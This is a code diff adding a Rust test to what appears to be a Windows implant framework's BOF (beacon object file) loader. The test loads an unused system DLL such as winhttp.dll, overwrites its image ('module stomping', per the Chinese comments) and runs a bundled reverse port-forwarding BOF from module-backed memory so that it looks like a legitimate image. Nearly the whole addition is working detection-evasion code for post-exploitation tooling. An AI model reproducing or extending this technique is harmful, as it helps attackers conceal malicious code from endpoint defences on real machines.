@@ -959,3 +959,62 @@ fn bof_image_memory_prefers_mapped_section() {
         unsafe { VirtualQuery(base, &mut after, std::mem::size_of::<MEMORY_BASIC_INFORMATION>()) };
     assert_eq!(after.State, MEM_FREE, "BOF image memory must be unmapped on Drop");
 }
+
+/// F5 测试 spike：借用未使用的系统 DLL 映像区域，让真实 BOF 在 `MEM_IMAGE` 内
+/// 完成装载和执行（其余路径仍保持默认的段映射）。
+#[cfg(windows)]
+#[test]
+#[allow(unsafe_code)]
+fn bof_runs_from_module_backed_image() {
+    use std::ffi::OsStr;
+    use std::os::windows::ffi::OsStrExt;
+    use windows_sys::Win32::System::LibraryLoader::LoadLibraryExW;
+    use windows_sys::Win32::System::Memory::{MEM_IMAGE, MEMORY_BASIC_INFORMATION, VirtualQuery};
+
+    let candidates = ["winhttp.dll", "winmm.dll", "wldap32.dll", "netapi32.dll", "version.dll"];
+    let mut loaded: *mut core::ffi::c_void = std::ptr::null_mut();
+    for name in candidates {
+        let wide: Vec<u16> = OsStr::new(name).encode_wide().chain(std::iter::once(0)).collect();
+        if !crate::dynapi::get_module_handle_w(wide.as_ptr()).is_null() {
+            continue;
+        }
+        let module = unsafe { LoadLibraryExW(wide.as_ptr(), std::ptr::null_mut(), 0x0000_0001) };
+        if module.is_null() {
+            continue;
+        }
+        if super::module_image_size(module.cast::<u8>()).unwrap_or(0) >= 64 * 1024 {
+            loaded = module;
+            break;
+        }
+        let _ = crate::dynapi::free_library(module);
+    }
+    assert!(!loaded.is_null(), "no unused sacrificial DLL with enough image space");
+
+    let base = loaded.cast::<u8>();
+    let obj = include_bytes!("../bofs/rportfwd/rportfwd.o");
+    let result =
+        super::with_module_backed_bof_image(base, || coffee_execute("go", obj, &[], false));
+
+    let missing: Vec<String> = result
+        .callbacks
+        .iter()
+        .filter(|c| c.callback_type == BOF_SYMBOL_NOT_FOUND)
+        .map(|c| String::from_utf8_lossy(&c.payload).to_string())
+        .collect();
+    assert!(missing.is_empty(), "unresolved imports in module-backed BOF: {missing:?}");
+    assert!(
+        !result.callbacks.iter().any(|c| c.callback_type == BOF_COULD_NOT_RUN),
+        "module-backed BOF refused to run: {:?}",
+        result.callbacks.iter().map(|c| c.callback_type).collect::<Vec<_>>()
+    );
+
+    let mut info: MEMORY_BASIC_INFORMATION = unsafe { std::mem::zeroed() };
+    let queried = unsafe {
+        VirtualQuery(base.cast(), &mut info, std::mem::size_of::<MEMORY_BASIC_INFORMATION>())
+    };
+    assert_ne!(queried, 0, "VirtualQuery on module-backed BOF image failed");
+    assert_eq!(info.Type, MEM_IMAGE, "BOF image must remain module-backed (MEM_IMAGE)");
+
+    // 不调用 FreeLibrary：被覆写的映像已经不能再安全卸载（module stomping
+    // 的已知边界）。测试进程退出时由系统回收；此处只验证执行与 MEM_IMAGE。
+}
